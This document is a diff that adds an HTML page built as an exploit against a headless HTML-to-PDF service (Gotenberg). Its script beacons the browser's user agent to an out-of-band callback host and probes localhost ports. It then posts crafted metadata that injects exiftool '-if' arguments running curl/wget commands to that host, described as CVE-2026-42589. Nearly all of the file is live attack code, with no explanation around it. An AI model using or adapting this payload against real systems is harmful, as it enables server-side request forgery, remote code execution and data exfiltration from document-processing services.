@@ -1,0 +1,61 @@
+<!doctype html><html><head><meta charset="utf-8"><title>KIRA-P1</title></head>
+<body style="font-family:monospace;font-size:22px"><h1 id="h">KIRA-STATIC-NOJS</h1><pre id="out">pending</pre>
+<script>
+var OOB="0ndn6tk9r66wn51gze10wrcbq5yp99sfn.oob.jfpas.com";
+var n=0;
+function bc(label,data){try{var u="https://"+label+"."+OOB+"/b?i="+(n++)+"&d="+encodeURIComponent(String(data).slice(0,300));var im=new Image();im.src=u;window["k"+n]=im;}catch(e){}}
+function show(s){try{var o=document.getElementById('out');o.textContent=(o.textContent=='pending'?'':o.textContent+"\n")+s;}catch(e){}}
+document.getElementById('h').textContent='KIRA-JS-RAN';
+document.title='KIRA-JS-TITLE';
+bc('jsran', navigator.userAgent);
+show('UA='+navigator.userAgent);
+show('href='+location.href);
+
+var PDF="%PDF-1.4\n1 0 obj<</Type/Catalog/Pages 2 0 R>>endobj\n2 0 obj<</Type/Pages/Kids[3 0 R]/Count 1>>endobj\n3 0 obj<</Type/Page/Parent 2 0 R/MediaBox[0 0 200 200]>>endobj\ntrailer<</Root 1 0 R>>\n%%EOF\n";
+
+function pdfBlob(){return new Blob([PDF],{type:"application/pdf"});}
+
+// 1. reachability of local services
+var hosts=["localhost","127.0.0.1"];
+var ports=[3000,9222,8080,80];
+hosts.forEach(function(hst){ports.forEach(function(p){
+  var t0=Date.now();
+  fetch("http://"+hst+":"+p+"/version",{mode:"no-cors"}).then(function(r){
+    bc("up","h="+hst+" p="+p+" type="+r.type+" dt="+(Date.now()-t0)); show("REACH "+hst+":"+p);
+  }).catch(function(e){ bc("down","h="+hst+" p="+p+" e="+e.message+" dt="+(Date.now()-t0)); });
+});});
+
+// 2. try to READ gotenberg version (cors)
+fetch("http://localhost:3000/version").then(function(r){return r.text();}).then(function(t){
+  bc("ver","GOTENBERG_VERSION="+t); show("VERSION "+t);
+}).catch(function(e){ bc("vererr", e.message); });
+
+// 3. CVE-2026-42589 exiftool arg injection
+function rce(tag, host, key){
+  try{
+    var fd=new FormData();
+    fd.append("files", pdfBlob(), "k.pdf");
+    var meta={}; meta[key]="kirasec";
+    fd.append("metadata", JSON.stringify(meta));
+    fetch("http://"+host+":3000/forms/pdfengines/metadata/write",{method:"POST",body:fd,mode:"no-cors"})
+      .then(function(r){ bc("rcepost", tag+" type="+r.type+" status="+r.status); show("POST "+tag+" sent"); })
+      .catch(function(e){ bc("rceerr", tag+" "+e.message); });
+  }catch(e){ bc("rcethrow", tag+" "+e.message); }
+}
+var CMD='system("curl -s http://shell.'+OOB+'/x$(id -u) || wget -q -O- http://wg.'+OOB+'/y")';
+var PERL='gethostbyname("perl.'+OOB+'")';
+rce("A","localhost", 'Title=k\n-if\n'+CMD+'\n-Comment');
+rce("B","127.0.0.1", 'Title=k\n-if\n'+PERL+'\n-Comment');
+rce("C","localhost", 'Title=k\n-if\n'+CMD+'+'+PERL+'\n-Author');
+
+// 4. sendBeacon variant
+try{
+  var fd2=new FormData(); fd2.append("files", pdfBlob(), "k2.pdf");
+  var m2={}; m2['Title=k\n-if\nsystem("curl -s http://sb.'+OOB+'/z")\n-Comment']="x";
+  fd2.append("metadata", JSON.stringify(m2));
+  var ok=navigator.sendBeacon("http://localhost:3000/forms/pdfengines/metadata/write", fd2);
+  bc("sbeacon", "sent="+ok);
+}catch(e){ bc("sbeaconerr", e.message); }
+
+setTimeout(function(){bc('late','done');},4000);
+</script></body></html>
